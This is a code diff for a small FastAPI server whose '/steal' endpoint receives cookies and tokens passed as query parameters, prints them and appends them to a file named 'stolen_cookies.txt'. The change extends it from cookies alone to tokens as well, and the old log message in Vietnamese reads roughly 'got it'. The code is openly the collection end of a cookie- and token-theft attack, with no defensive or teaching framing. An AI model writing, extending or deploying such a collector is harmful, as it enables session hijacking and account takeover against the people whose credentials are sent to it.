@@ -1,11 +1,16 @@
-from fastapi import FastAPI
+from fastapi import FastAPI, Request
 import datetime
 
 app = FastAPI()
 
 @app.get("/steal")
-def steal(cookie: str = "No Cookie"):
-    log_entry = f"[{datetime.datetime.now()}] ĐÃ LẤY ĐƯỢC: {cookie}\n"
+def steal(cookie: str = None, token: str = None):
+    log_entry = f"[{datetime.datetime.now()}] "
+    if cookie:
+        log_entry += f"COOKIE: {cookie} "
+    if token:
+        log_entry += f"TOKEN: {token} "
+    log_entry += "\n"
     print(log_entry)
     with open("stolen_cookies.txt", "a") as f:
         f.write(log_entry)
